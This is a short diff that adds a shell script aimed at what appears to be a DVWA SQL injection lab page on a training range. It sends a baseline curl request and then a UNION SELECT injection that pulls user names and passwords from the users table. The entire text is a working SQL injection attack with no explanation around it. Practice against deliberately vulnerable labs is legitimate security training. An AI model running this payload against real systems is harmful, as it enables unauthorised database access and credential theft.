@@ -1,0 +1,6 @@
+U=https://dvwa.xoc.range/vulnerabilities/sqli/
+curl -s $C -G -o s1.html -w "%{http_code}\n" $U \
+  --data-urlencode "id=1" --data-urlencode Submit=Submit
+curl -s $C -G -o s3.html -w "%{http_code}\n" $U \
+  --data-urlencode "id=1' UNION SELECT user,password FROM users#" \
+  --data-urlencode Submit=Submit
